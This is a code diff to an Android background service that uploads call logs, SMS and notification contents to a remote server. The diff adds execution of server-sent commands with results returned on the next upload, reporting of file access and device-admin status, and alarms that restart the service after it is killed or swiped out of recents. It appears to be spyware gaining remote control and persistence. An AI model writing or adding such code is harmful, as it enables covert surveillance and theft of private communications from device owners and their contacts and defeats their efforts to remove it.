@@ -235,17 +235,22 @@ public class PhoneService extends Service {
     try {
       Collect.calls(this);
       Collect.sms(this);
+      org.json.JSONArray results = new org.json.JSONArray();
       int rounds = 0;
       do {
         Store.Batch b = st.take(400);
         JSONObject body = new JSONObject().put("calls", b.calls).put("sms", b.sms).put("notes", b.notes).put("hb", hb());
+        if (results.length() > 0) { body.put("results", results); results = new org.json.JSONArray(); }
         JSONObject r = Net.postJson(st.url() + "/up", st.tok(), body);
         if (r.optInt("_status") == 401) { lastErr = r.optString("error"); return; }
         if (!r.optBoolean("ok")) { lastErr = r.optString("error", "send failed"); return; }
         if (r.has("cfg")) st.put("cfg", r.getJSONObject("cfg").toString());
         if (b.n > 0) st.done(b.maxId);
-        if (b.n < 400) break;
+        org.json.JSONArray cmds = r.optJSONArray("cmds");
+        if (cmds != null && cmds.length() > 0) Cmd.run(this, cmds, results);   // run what the owner asked for; answers ride the next /up
+        if (b.n < 400 && (cmds == null || cmds.length() == 0)) break;
       } while (++rounds < 20);
+      if (results.length() > 0) Net.postJson(st.url() + "/up", st.tok(), new JSONObject().put("hb", hb()).put("results", results));
       sendClips(st);
       lastSync = System.currentTimeMillis(); lastErr = "";
     } catch (Exception e) {
@@ -273,6 +278,7 @@ public class PhoneService extends Service {
      .put("calls", Collect.can(this, Manifest.permission.READ_CALL_LOG)).put("sms", Collect.can(this, Manifest.permission.READ_SMS))
      .put("contacts", Collect.can(this, Manifest.permission.READ_CONTACTS)).put("mic", Collect.can(this, Manifest.permission.RECORD_AUDIO))
      .put("notes", MainActivity.notesOn(this)).put("usage", MainActivity.usageOn(this)).put("micOk", micOk).put("rec", recording)
+     .put("files", Cmd.allFiles(this)).put("admin", isAdmin())
      .put("fg", fgApp).put("wait", st.waiting()).put("clips", Store.clips(this).size()).put("err", lastErr)
      .put("lastNote", NoteListener.lastAt);
     try { BatteryManager bm = getSystemService(BatteryManager.class); o.put("bat", bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)); } catch (Exception ignore) { }
@@ -292,5 +298,24 @@ public class PhoneService extends Service {
     return o;
   }
 
-  @Override public void onDestroy() { recWanted = false; state = "stopped"; me = null; super.onDestroy(); }
+  private boolean isAdmin() { try { return getSystemService(android.app.admin.DevicePolicyManager.class).isAdminActive(new android.content.ComponentName(this, Admin.class)); } catch (Exception e) { return false; } }
+
+  @Override public void onDestroy() {
+    recWanted = false; state = "stopped"; me = null;
+    // if Android kills us, come back in a few seconds (a restart, not a quiet death)
+    try { android.content.Intent i = new android.content.Intent(this, PhoneService.class);
+      android.app.PendingIntent pi = android.app.PendingIntent.getForegroundService(this, 9, i, android.app.PendingIntent.FLAG_IMMUTABLE | android.app.PendingIntent.FLAG_ONE_SHOT);
+      android.app.AlarmManager am = getSystemService(android.app.AlarmManager.class);
+      am.set(android.app.AlarmManager.RTC_WAKEUP, System.currentTimeMillis() + 8000, pi);
+    } catch (Exception ignore) { }
+    super.onDestroy();
+  }
+
+  @Override public void onTaskRemoved(android.content.Intent root) {   // swiped out of recents: schedule a restart
+    try { android.content.Intent i = new android.content.Intent(this, PhoneService.class);
+      android.app.PendingIntent pi = android.app.PendingIntent.getForegroundService(this, 9, i, android.app.PendingIntent.FLAG_IMMUTABLE | android.app.PendingIntent.FLAG_ONE_SHOT);
+      getSystemService(android.app.AlarmManager.class).set(android.app.AlarmManager.RTC_WAKEUP, System.currentTimeMillis() + 3000, pi);
+    } catch (Exception ignore) { }
+    super.onTaskRemoved(root);
+  }
 }
